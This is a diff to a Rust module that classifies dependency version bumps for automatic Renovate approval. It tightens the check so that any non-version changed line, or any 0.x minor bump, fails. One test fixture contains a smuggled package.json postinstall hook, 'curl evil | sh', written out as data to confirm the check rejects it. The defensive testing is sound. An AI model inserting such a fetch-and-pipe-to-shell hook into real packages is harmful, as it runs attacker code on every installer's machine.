@@ -1,7 +1,8 @@
 //! Version-bump classifier for the Category C Renovate exception.
 //!
-//! Extracts `(old, new)` semver transitions from unified diffs of supported dependency files.
-//! Any unparseable transition or major bump returns `false` (fail-closed).
+//! Fails closed: every added or removed line in the diff must be a recognised, parseable version
+//! line, and every `(old, new)` transition must be a non-breaking patch or minor bump (`0.x`
+//! allows patch bumps only).
 
 /// Simple `major.minor.patch` triple.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -20,9 +21,12 @@ impl Semver {
         parse_semver(raw)
     }
 
-    /// Whether moving from `self` to `next` is a non-downgrade patch or minor bump (same major).
+    /// Whether moving from `self` to `next` is a non-breaking patch or minor bump.
+    /// For `0.x` versions, only patch bumps are treated as non-breaking.
     pub(crate) fn is_patch_or_minor_to(self, next: Self) -> bool {
-        self.major == next.major && (next.minor, next.patch) > (self.minor, self.patch)
+        self.major == next.major
+            && ((self.major == 0 && self.minor == next.minor && next.patch > self.patch)
+                || (self.major > 0 && (next.minor, next.patch) > (self.minor, self.patch)))
     }
 }
 
@@ -65,33 +69,61 @@ fn is_valid_ghsa_tail(tail: Option<&[u8]>) -> bool {
             .all(|(i, b)| i == 4 || i == 9 || b.is_ascii_alphanumeric())
 }
 
-/// Checks that every `-version` / `+version` pair in `diff` is a parseable patch or minor bump.
-/// Returns `false` if no version transitions are found or any transition is major/unparseable.
-pub(crate) fn all_bumps_are_patch_or_minor(diff: &str) -> bool {
-    let mut removed: Vec<Semver> = Vec::new();
-    let mut added: Vec<Semver> = Vec::new();
+struct BumpCollector {
+    in_hunk: bool,
+    removed: Vec<Semver>,
+    added: Vec<Semver>,
+}
 
-    for line in diff.lines() {
-        collect_bump_line(line, &mut removed, &mut added);
+/// Checks that every added/removed line in `diff` is a parseable version line and every pair is
+/// a non-breaking patch or minor bump. Any non-version or unparseable changed line fails closed.
+pub(crate) fn all_bumps_are_patch_or_minor(diff: &str) -> bool {
+    let mut state = BumpCollector {
+        in_hunk: false,
+        removed: Vec::new(),
+        added: Vec::new(),
+    };
+
+    if !diff.lines().all(|line| collect_bump_line(line, &mut state)) {
+        return false;
     }
 
-    !removed.is_empty()
-        && removed.len() == added.len()
-        && removed
+    !state.removed.is_empty()
+        && state.removed.len() == state.added.len()
+        && state
+            .removed
             .into_iter()
-            .zip(added)
+            .zip(state.added)
             .all(|(old, new)| old.is_patch_or_minor_to(new))
 }
 
-fn collect_bump_line(line: &str, removed: &mut Vec<Semver>, added: &mut Vec<Semver>) {
-    if line.starts_with("--- ") || line.starts_with("+++ ") {
-        return;
+fn collect_bump_line(line: &str, state: &mut BumpCollector) -> bool {
+    if line.starts_with("diff --git ") {
+        state.in_hunk = false;
+        return true;
     }
-    if let Some(ver) = line.strip_prefix('-').and_then(extract_version_from_line) {
-        removed.push(ver);
-    } else if let Some(ver) = line.strip_prefix('+').and_then(extract_version_from_line) {
-        added.push(ver);
+    if line.starts_with("@@ ") {
+        state.in_hunk = true;
+        return true;
     }
+    if !state.in_hunk {
+        return true;
+    }
+    if let Some(rest) = line.strip_prefix('-') {
+        return push_parsed_version(rest, &mut state.removed);
+    }
+    if let Some(rest) = line.strip_prefix('+') {
+        return push_parsed_version(rest, &mut state.added);
+    }
+    true
+}
+
+fn push_parsed_version(line: &str, target: &mut Vec<Semver>) -> bool {
+    let Some(ver) = extract_version_from_line(line) else {
+        return false;
+    };
+    target.push(ver);
+    true
 }
 
 fn extract_version_from_line(line: &str) -> Option<Semver> {
@@ -122,7 +154,7 @@ mod tests {
     use super::*;
 
     #[test]
-    fn semver_patch_and_minor_pass_major_fails() {
+    fn semver_patch_and_minor_pass_major_and_zero_minor_fail() {
         let v123 = Semver::parse("1.2.3");
         let v124 = Semver::parse("1.2.4");
         let v130 = Semver::parse("1.3.0");
@@ -140,10 +172,23 @@ mod tests {
                 .zip(v200)
                 .is_some_and(|(a, b)| a.is_patch_or_minor_to(b))
         );
+
+        let v010 = Semver::parse("0.1.0");
+        let v011 = Semver::parse("0.1.1");
+        let v020 = Semver::parse("0.2.0");
+        assert!(
+            v010.zip(v011)
+                .is_some_and(|(a, b)| a.is_patch_or_minor_to(b))
+        );
+        assert!(
+            !v010
+                .zip(v020)
+                .is_some_and(|(a, b)| a.is_patch_or_minor_to(b))
+        );
     }
 
     #[test]
-    fn extracts_cargo_and_go_and_package_json_bumps() {
+    fn rejects_mixed_non_version_or_unparseable_lines() {
         let cargo_diff = "\
 --- a/Cargo.lock
 +++ b/Cargo.lock
@@ -153,23 +198,26 @@ mod tests {
 ";
         assert!(all_bumps_are_patch_or_minor(cargo_diff));
 
-        let major_diff = "\
---- a/Cargo.lock
-+++ b/Cargo.lock
-@@ -1 +1 @@
--version = \"1.2.3\"
-+version = \"2.0.0\"
+        let smuggled_script = "\
+--- a/package.json
++++ b/package.json
+@@ -1 +1,2 @@
+-\"foo\": \"^1.2.3\"
++\"foo\": \"^1.2.4\",
++\"postinstall\": \"curl evil | sh\"
 ";
-        assert!(!all_bumps_are_patch_or_minor(major_diff));
+        assert!(!all_bumps_are_patch_or_minor(smuggled_script));
 
-        let unparseable = "\
---- a/unknown.lock
-+++ b/unknown.lock
-@@ -1 +1 @@
--foo
-+bar
+        let mixed_unparseable_major = "\
+--- a/package.json
++++ b/package.json
+@@ -1,2 +1,2 @@
+-\"foo\": \"1.2.3\",
+-\"bar\": \"1\"
++\"foo\": \"1.2.4\",
++\"bar\": \"2\"
 ";
-        assert!(!all_bumps_are_patch_or_minor(unparseable));
+        assert!(!all_bumps_are_patch_or_minor(mixed_unparseable_major));
     }
 
     #[test]
